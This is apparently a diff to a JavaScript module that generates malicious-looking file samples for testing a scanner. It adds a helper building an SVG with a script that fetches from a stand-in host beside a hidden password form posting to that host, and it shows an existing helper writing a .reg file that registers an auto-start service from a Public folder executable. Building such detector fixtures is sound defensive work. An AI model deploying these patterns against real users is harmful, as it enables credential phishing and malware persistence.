@@ -18,6 +18,8 @@
 //                            the member's number, or `text` repeated to
 //                            `len` characters
 //   reg(key)                 a .reg file that adds a service under `key`
+//   svgScript(comment)       an SVG whose script holds `comment` and a fetch,
+//                            beside a password form in a foreignObject
 // ════════════════════════════════════════════════════════════════════════════
 
 const ZD = require('./zip-damage.js');
@@ -64,4 +66,11 @@ function reg(key) {
   return Buffer.from('Windows Registry Editor Version 5.00\r\n\r\n[' + key + ']\r\n"ImagePath"="C:\\\\Users\\\\Public\\\\u.exe"\r\n"Start"=dword:00000002\r\n');
 }
 
-module.exports = { scf, manySections, jar, urls, hiddenText, manyMembers, reg };
+function svgScript(comment) {
+  return Buffer.from('<svg xmlns="http://www.w3.org/2000/svg" width="10" height="10">\n'
+    + '<script><![CDATA[/* ' + comment + ' */ fetch("https://example.invalid/x")]]></script>\n'
+    + '<foreignObject width="10" height="10"><div xmlns="http://www.w3.org/1999/xhtml"><form action="https://example.invalid/p">'
+    + '<input type="password" name="p"/></form></div></foreignObject>\n</svg>\n');
+}
+
+module.exports = { svgScript, scf, manySections, jar, urls, hiddenText, manyMembers, reg };
